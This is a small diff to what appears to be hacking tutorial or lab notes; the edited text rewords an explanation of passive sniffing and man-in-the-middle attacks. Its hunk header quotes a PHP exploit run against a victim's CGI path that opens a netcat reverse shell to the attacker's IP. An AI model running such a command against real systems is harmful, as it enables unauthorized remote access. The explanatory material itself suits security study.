@@ -24,7 +24,7 @@ php 34766.php -u http://VictimIP/cgi-bin/underworld/ -c "nc -e /bin/bash OurIP 4
  
 - At this point is important to understand how a **man in the middle attack** works and in general a **passive sniffing** is executed, as minimal aspect we need to locate a network, Specifically a **vulnerable network** that allows us to spy on it, Let's take a closer look at this:
 
-      passive sniffing exists in vulnerable contexts when a hub is in use which makes it much easier for hackers to monitor and capturing of network traffic without actively injecting any packets into the network. No injected packets and no modification of traffic makes it quiet.
+Passive sniffing exists in vulnerable contexts where a hub is in use, which makes it much easier for hackers to monitor and capture network traffic without actively injecting any packets into the network. The absence of injected packets and traffic modifications makes this attack completely stealthy.
 
 ```
 The primary danger of passive sniffing is its invisibility.
